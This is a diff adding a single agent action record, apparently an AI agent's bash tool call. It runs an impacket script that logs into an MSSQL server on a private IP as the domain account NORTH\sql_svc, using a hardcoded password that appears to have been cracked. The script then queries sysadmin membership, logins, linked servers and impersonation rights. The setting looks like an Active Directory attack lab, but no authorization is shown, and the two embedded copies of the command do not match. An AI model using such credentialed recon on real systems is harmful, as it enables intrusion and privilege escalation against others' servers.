@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","command":"python3 - \u003c\u003c'PY'\nfrom impacket.tds import MSSQL\ndef q(ip, user, pw, dom, sqls):\n    print('='*30, f'{dom}\\\\{user} -\u003e {ip}:1433')\n    try:\n        m=MSSQL(ip, 1433, ip, '', '')\n        m.connect()\n        m.login('master', user, pw, dom)\n        print('  login OK')\n    except Exception as e:\n        print('  login FAIL', type(e).__name__, str(e)[:160]); return\n    for s in sqls:\n        try:\n            rows=m.sql_query(s)\n            print(f'  \u003e {s}')\n            for r in (rows or [])[:8]: print('    ', r)\n        except Exception as e:\n            print(f'  \u003e {s} ERR {type(e).__name__}: {str(e)[:160]}')\n    try: m.disconnect()\n    except Exception: pass\nsqls=[\n \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin'), SUSER_SNAME()\",\n \"SELECT name, type_desc, is_disabled FROM sys.server_principals WHERE type IN ('S','U','G')\",\n \"EXEC sp_linkedservers\",\n \"SELECT name, product, provider, data_source, is_linked FROM sys.servers\",\n \"SELECT orig_login, execute_as_principal_id FROM sys.server_permissions WHERE permission_name='IMPERSONATE'\",\n \"SELECT IS_SRVROLEMEMBER('sysadmin','sa')\",\n]\nq('192.168.56.22','sql_svc','YouWillNotKerboroast1ngMeeeeee','NORTH', sqls)\nPY","directly_call_tool_name":"bash","directly_call_tool_params":{"accepted-exit-codes":"0,1","command":"python3 - \u003c\u003c'PY'\nfrom impacket.tds import MSSQL\ndef q(ip, user, pw, dom, sqls):\n    print('='*30, f'{dom}\\\\{user} -\u003e {ip}:1433')\n    try:\n        m=MSSQL(ip, 1433, ip, '', '')\n        m.connect()\n        m.login('master', user, pw, dom)\n        print('  login OK')\n    except Exception as e:\n        print('  login FAIL', type(e).__name__, str(e)[:160]); return\n    for s in sqls:\n        try:\n            rows=m.sql_query(s)\n            print(f'  \u003e {s}')\n            for r in (rows or [])[:8]: print('    ', r)\n        except Exception as e:\n            print(f'  \u003e {s} ERR {type(e).__name__}: {str(e)[:160]}')\n    try: m.disconnect()\n    except Exception: pass\nsqls=[\n \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin'), SUSER_SNAME()\",\n \"SELECT name, type_desc, is_disabled FROM sys.server_principals WHERE type IN ('S','U','G')\",\n \"EXEC sp_linkedservers\",\n \"SELECT name, product, provider, data_source, is_linked FROM sys.servers\",\n \"SELECT IS_SRVROLEMEMBER('sysadmin','sa')\",\n]\nq('192.168.56.22','sql_svc','YouWillNotKerboroast1ngMeeeeee','NORTH', sqls)\nPY","timeout":180}}
+```
+
